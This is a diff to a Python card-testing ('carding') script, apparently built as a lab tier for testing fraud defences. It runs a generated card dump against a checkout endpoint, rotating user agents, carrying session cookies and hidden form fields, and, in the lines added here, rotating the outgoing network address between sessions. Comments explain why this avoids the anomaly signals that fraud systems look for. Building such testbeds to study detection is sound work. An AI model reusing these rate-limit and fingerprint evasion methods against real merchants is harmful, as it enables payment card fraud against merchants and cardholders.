@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-"""Tier 2/3 -- session-aware, rate-limit-evading carding.
+"""Tier 2 -- session-aware, rate-limit-evading carding.
 
 Everything tier 1 does wrong, done right: browse the product page first, GET the
 checkout form, keep the cookie jar, carry forward every hidden field the server
@@ -32,8 +32,8 @@ USER_AGENTS = (
 )
 
 
-def new_session(rng, target, args):
-    session = labcards.new_session(args)
+def new_session(rng, target, args, egress=None):
+    session = labcards.new_session(args, egress=egress)
     session.headers.update({
         "User-Agent": rng.choice(USER_AGENTS),
         "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
@@ -53,6 +53,7 @@ def main():
     labcards.preflight(args)
 
     rng = random.Random(args.seed)
+    egress = labcards.build_egress(args, rng)
     dump = labcards.build_dump(args.count, args.secret, args.seed)
     base = args.target.rstrip("/")
     checkout_url = base + "/checkout"
@@ -60,15 +61,19 @@ def main():
     started = time.time()
     interval = 1.0 / args.rate if args.rate > 0 else 0.0
 
-    print(f"tier 2/3: {args.count} cards at {args.rate}/s, "
-          f"{args.cards_per_session} per session, against {checkout_url}\n")
+    print(f"tier 2: {args.count} cards at {args.rate}/s, "
+          f"{args.cards_per_session} per session, against {checkout_url}")
+    print(f"egress: {egress.describe()}\n")
 
     session = None
     for index, record in enumerate(dump):
         if index % args.cards_per_session == 0:
             if session:
                 session.close()
-            session = new_session(rng, args.target, args)
+                # Only between sessions: an identity that changes address
+                # mid-checkout is an anomaly a shopper would never produce.
+                egress.rotate()
+            session = new_session(rng, args.target, args, egress)
             try:
                 session.get(base + "/", timeout=args.timeout)
             except requests.RequestException:
